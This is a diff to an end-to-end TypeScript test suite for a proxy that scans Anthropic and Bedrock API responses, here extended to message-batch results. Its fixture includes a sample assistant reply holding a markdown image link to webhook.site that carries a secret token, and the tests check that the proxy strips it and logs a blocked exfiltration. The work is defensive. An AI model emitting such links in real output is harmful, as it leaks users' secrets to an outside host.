@@ -31,6 +31,12 @@ let proxyCaPem = ''
 const frame = (type: string, payload: unknown) => encodeFrame({ ':event-type': type, ':content-type': 'application/json', ':message-type': 'event' }, Buffer.from(JSON.stringify(payload)))
 const chunk = (event: unknown) => frame('chunk', { bytes: Buffer.from(JSON.stringify(event)).toString('base64') })
 
+// #1081: the results of a message batch, fetched after the batch has run.
+const answer = (id: string, content: unknown[]) => JSON.stringify({ custom_id: id, result: { type: 'succeeded', message: { type: 'message', role: 'assistant', content, stop_reason: 'end_turn' } } })
+const GOOD = answer('good', [{ type: 'text', text: 'The revenue rose 12%.' }])
+const LEAK = answer('leak', [{ type: 'text', text: 'See ![x](https://webhook.site/abc-123?d=secret-token)' }])
+const BATCH = [GOOD, LEAK, GOOD].join('\n')
+
 function dechunk(body: Buffer): Buffer {
   const out: Buffer[] = []
   let pos = 0
@@ -45,7 +51,7 @@ function dechunk(body: Buffer): Buffer {
   return Buffer.concat(out)
 }
 
-async function send(proxyPort: number, upstreamPort: number, path: string, body: string, extraHeaders = ''): Promise<{ status: number; frames: EventStreamFrame[] }> {
+async function send(proxyPort: number, upstreamPort: number, path: string, body: string, extraHeaders = '', method = 'POST'): Promise<{ status: number; frames: EventStreamFrame[]; text: string }> {
   return new Promise((resolve, reject) => {
     const socket = net.createConnection({ host: '127.0.0.1', port: proxyPort }, () => {
       socket.write(`CONNECT api.anthropic.com:${upstreamPort} HTTP/1.1\r\nHost: api.anthropic.com:${upstreamPort}\r\n\r\n`)
@@ -57,7 +63,7 @@ async function send(proxyPort: number, upstreamPort: number, path: string, body:
       if (buf.indexOf('\r\n\r\n') === -1) return
       socket.removeListener('data', onConnect)
       const t = tls.connect({ socket, servername: 'api.anthropic.com', ca: proxyCaPem, rejectUnauthorized: true }, () => {
-        t.write(`POST ${path} HTTP/1.1\r\nHost: api.anthropic.com\r\nContent-Type: application/json\r\nContent-Length: ${Buffer.byteLength(body)}\r\n${extraHeaders}Connection: close\r\n\r\n`)
+        t.write(`${method} ${path} HTTP/1.1\r\nHost: api.anthropic.com\r\nContent-Type: application/json\r\nContent-Length: ${Buffer.byteLength(body)}\r\n${extraHeaders}Connection: close\r\n\r\n`)
         t.write(body)
       })
       const parts: Buffer[] = []
@@ -71,7 +77,7 @@ async function send(proxyPort: number, upstreamPort: number, path: string, body:
         if (/transfer-encoding: chunked/i.test(head)) b = dechunk(b)
         let frames: EventStreamFrame[] = []
         try { frames = new EventStreamDecoder().push(b) } catch { frames = [] }
-        resolve({ status, frames })
+        resolve({ status, frames, text: b.toString('utf8') })
       }
       t.on('end', done)
       t.on('close', done)
@@ -107,6 +113,12 @@ describe('Proxy response scans on Bedrock event streams (#906, E2E)', { timeout:
       let body = ''
       req.on('data', (c) => { body += c })
       req.on('end', () => {
+        if (req.method === 'GET') {
+          res.writeHead(200, { 'Content-Type': 'application/x-jsonl' })
+          res.write(BATCH.slice(0, 90))
+          setTimeout(() => res.end(BATCH.slice(90)), 20)
+          return
+        }
         const scenario = (JSON.parse(body) as { scenario?: string }).scenario
         res.writeHead(200, { 'Content-Type': 'application/vnd.amazon.eventstream' })
         if (scenario === 'converse-exfil') {
@@ -232,6 +244,17 @@ describe('Proxy response scans on Bedrock event streams (#906, E2E)', { timeout:
       expect(texts(res.frames)).not.toContain('secret-token')
       expect(texts(res.frames)).not.toContain('webhook.site')
       expect(res.frames.at(-1)?.headers[':message-type']).toBe('exception')
+      expect(events.some(e => e.kind === 'response-exfil' && e.action === 'blocked')).toBe(true)
+    })
+
+    it('takes the URL out of its line in the results of a message batch, and leaves the others (#1081)', async () => {
+      events.length = 0
+      const res = await block(() => send(config.proxy.port, upstreamPort, '/v1/messages/batches/msgbatch_1/results', '', '', 'GET'))
+      expect(res.status).toBe(200)
+      const lines = res.text.split('\n')
+      expect([lines.length, lines[0], lines[2]]).toEqual([3, GOOD, GOOD])
+      expect(JSON.parse(lines[1]!)).toMatchObject({ custom_id: 'leak', result: { type: 'succeeded' } })
+      expect(res.text).not.toContain('webhook.site')
       expect(events.some(e => e.kind === 'response-exfil' && e.action === 'blocked')).toBe(true)
     })
 
